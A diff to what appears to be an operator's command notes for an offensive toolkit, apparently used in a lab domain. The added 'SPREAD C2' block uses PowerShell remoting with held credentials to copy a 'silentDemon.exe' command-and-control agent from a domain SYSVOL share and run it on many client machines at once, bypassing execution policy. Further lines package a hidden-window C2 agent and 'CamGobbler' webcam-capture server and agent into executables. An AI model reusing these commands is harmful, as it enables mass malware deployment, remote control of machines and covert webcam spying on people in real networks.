@@ -81,18 +81,26 @@ Invoke-Command -ComputerName PROD-01 -Credential $cred -ScriptBlock {
     shutdown /r /t 0
 } -ArgumentList $cred
 
+SPREAD C2:
+Invoke-Command -ComputerName $clients -Credential $cred -ScriptBlock {
+    param($c)
+    New-PSDrive -Name "Sysvol" -PSProvider FileSystem -Root "\\kingslanding.corp.nvidia.test\SYSVOL" -Credential $c
+    Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force
+    Copy-item -Path "Sysvol:\silentDemon.exe" -Destination C:\silentDemon.exe
+    C:\silentDemon.exe
+} -ArgumentList $cred -ThrottleLimit 30
+
 
 TO-EXE:
-
-GOCRAZY:
+    GOCRAZY:
 ps2exe -inputFile .\PS1-er\GO-CRAZY\goCrazyNoisey.ps1 -outputFile .\PS1-er\GO-CRAZY\goCrazyNoisey.exe
 
-SilentDemonAgent:
+    SilentDemonAgent:
 .\PS1-er\pyins.ps1 -Distpath PY-er\C2\silent_demon\EXE-er\ -PYscript PY-er\C2\silent_demon\agent\app.py -AdminRequired -NoWindow
 
-CamGobblerServer:
+    CamGobblerServer:
 .\PS1-er\pyins.ps1 -Distpath .\PY-er\CAM\EXE-er\ -PYscript .\PY-er\CAM\server\camGobblerServer.py 
 
-CamGobblerAgent:
+    CamGobblerAgent:
 .\PS1-er\pyins.ps1 -Distpath .\PY-er\CAM\EXE-er\ -PYscript .\PY-er\CAM\agent\camGobblerAgent.py -NoWindow
 
